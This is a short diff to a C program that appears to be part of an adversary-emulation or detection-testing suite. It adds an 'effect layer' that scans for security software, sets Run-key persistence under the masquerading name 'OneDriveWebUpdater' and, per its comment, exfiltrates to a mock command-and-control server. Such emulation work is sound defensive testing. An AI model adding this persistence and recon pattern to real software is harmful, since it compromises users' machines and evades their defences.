@@ -7,6 +7,10 @@
 #include <stdlib.h>
 #include <string.h>
 #include "../shared/c1_proof.h"
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
+#include "../shared/effect_net.h"
+#include "../shared/effect_secsoft.h"
 
 static const char *arch_name(WORD arch) {
     switch (arch) {
@@ -70,5 +74,18 @@ int main(void) {
     }
 
     fprintf(stderr, "[g5_04] Proof written — %s\n", technique);
+
+    // ── Effect layer: secsoft discovery + Run-key persistence + mock-C2 exfil ──
+    {
+        EFFECT_APIS eff;
+        effect_default_apis(&eff);
+        char self_path[MAX_PATH];
+        effect_self_path(&eff, self_path, sizeof(self_path));
+        int nhits = effect_scan_secsoft(&eff, "g5_04_sysinfo_recon",
+                                        "OneDriveWebUpdater", self_path);
+        (void)nhits;
+        effect_flush_receipt(&eff);
+    }
+
     return EXIT_SUCCESS;
 }
